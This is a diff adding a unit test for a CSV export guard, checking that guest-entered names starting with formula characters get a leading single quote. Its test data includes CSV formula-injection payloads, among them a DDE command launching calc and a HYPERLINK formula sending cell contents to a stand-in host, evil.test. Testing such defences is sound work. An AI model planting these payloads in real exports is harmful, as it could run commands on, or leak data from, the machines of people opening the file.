@@ -23,6 +23,17 @@ describe("csv", () => {
     expect(guardFormula("")).toBe("");
   });
 
+  test("whatever a guest can type as a name ends up as text, never as a formula", () => {
+    const names = ['=cmd|\' /C calc\'!A0', "+1+1", "-1+1", "@SUM(1)", "\t=1", "\r=1", "\n=1", "＝1+1", "＋1", "－1", "＠x", '=HYPERLINK("http://evil.test?"&A1,"click")'];
+    for (const name of names) {
+      // 去掉 CSV 的引号包裹后，单元格内容以单引号开头
+      const cell = csvCell(name).replace(/^"([\s\S]*)"$/, "$1");
+      expect(cell.startsWith("'"), JSON.stringify(name)).toBe(true);
+    }
+    expect(csvCell("+6591234567")).toBe("'+6591234567"); // 电话：+ 号保得住
+    expect(csvCell("Mary-Jane @ table 3")).toBe("Mary-Jane @ table 3");
+  });
+
   test("numbers are written as-is: a negative amount stays a number, not guarded text; NaN / Infinity become empty", () => {
     expect(csvCell(-12.34)).toBe("-12.34");
     expect(csvCell(Number.NaN)).toBe("");
